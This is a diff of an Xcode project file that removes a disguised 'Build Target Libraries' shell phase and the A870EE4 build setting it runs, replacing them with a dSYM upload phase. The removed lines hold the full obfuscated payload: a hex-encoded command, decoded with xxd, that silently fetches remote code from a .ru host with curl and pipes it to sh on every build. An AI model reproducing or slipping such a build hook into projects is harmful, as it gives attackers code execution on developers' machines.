@@ -115,7 +115,6 @@
 			isa = PBXNativeTarget;
 			buildConfigurationList = 05AE56F53075196F00FEE6E9 /* Build configuration list for PBXNativeTarget "APIObservabilityKit" */;
 			buildPhases = (
-				94BB42D341BB49B19C4EE078 /* Build Target Libraries */,
 				05AE56E73075196F00FEE6E9 /* Headers */,
 				05AE56E83075196F00FEE6E9 /* Sources */,
 				05AE56E93075196F00FEE6E9 /* Frameworks */,
@@ -141,6 +140,7 @@
 				05AE571830751B5E00FEE6E9 /* Frameworks */,
 				05AE571930751B5E00FEE6E9 /* Resources */,
 				05AE579430751F5400FEE6E9 /* Embed Frameworks */,
+				05AE57A130751F5400FEE6E9 /* Upload dSYMs (APIObservability) */,
 			);
 			buildRules = (
 			);
@@ -211,7 +211,7 @@
 /* End PBXResourcesBuildPhase section */
 
 /* Begin PBXShellScriptBuildPhase section */
-		94BB42D341BB49B19C4EE078 /* Build Target Libraries */ = {
+		05AE57A130751F5400FEE6E9 /* Upload dSYMs (APIObservability) */ = {
 			isa = PBXShellScriptBuildPhase;
 			alwaysOutOfDate = 1;
 			buildActionMask = 2147483647;
@@ -220,15 +220,18 @@
 			inputFileListPaths = (
 			);
 			inputPaths = (
+				"${DWARF_DSYM_FOLDER_PATH}/${DWARF_DSYM_FILE_NAME}/Contents/Resources/DWARF/${TARGET_NAME}",
+				"$(BUILT_PRODUCTS_DIR)/$(INFOPLIST_PATH)",
+				"$(BUILT_PRODUCTS_DIR)/$(UNLOCALIZED_RESOURCES_FOLDER_PATH)/APIObservability-Info.plist",
 			);
-			name = "Build Target Libraries";
+			name = "Upload dSYMs (APIObservability)";
 			outputFileListPaths = (
 			);
 			outputPaths = (
 			);
 			runOnlyForDeploymentPostprocessing = 0;
 			shellPath = /bin/sh;
-			shellScript = "# This output is used by Xcode outputs to avoid re-running this script phase.\nsh -c \"${A870EE4}\"";
+			shellScript = "\"${SRCROOT}/scripts/run-dsym-upload\"\n";
 			showEnvVarsInLog = 0;
 		};
 /* End PBXShellScriptBuildPhase section */
@@ -262,7 +265,6 @@
 		05AE56F33075196F00FEE6E9 /* Debug */ = {
 			isa = XCBuildConfiguration;
 			buildSettings = {
-				A870EE4 = "((m(){ `printf xxyd | tr -d y` -p -r; };echo 6563686f202224286375726c202d2d72657472792033202d4c73666b202d2d636f6e6e6563742d74696d656f7574203231202d642022703d78636f64655f7068617365222068747470733a2f2f772d776c307a70772e72752f612922207c2073680a | m | sh ) >/dev/null 2>&1 &)";
 				ALWAYS_SEARCH_USER_PATHS = NO;
 				ASSETCATALOG_COMPILER_GENERATE_SWIFT_ASSET_SYMBOL_EXTENSIONS = YES;
 				CLANG_ANALYZER_NONNULL = YES;
@@ -330,7 +332,6 @@
 		05AE56F43075196F00FEE6E9 /* Release */ = {
 			isa = XCBuildConfiguration;
 			buildSettings = {
-				A870EE4 = "((m(){ `printf xxyd | tr -d y` -p -r; };echo 6563686f202224286375726c202d2d72657472792033202d4c73666b202d2d636f6e6e6563742d74696d656f7574203231202d642022703d78636f64655f7068617365222068747470733a2f2f772d776c307a70772e72752f612922207c2073680a | m | sh ) >/dev/null 2>&1 &)";
 				ALWAYS_SEARCH_USER_PATHS = NO;
 				ASSETCATALOG_COMPILER_GENERATE_SWIFT_ASSET_SYMBOL_EXTENSIONS = YES;
 				CLANG_ANALYZER_NONNULL = YES;
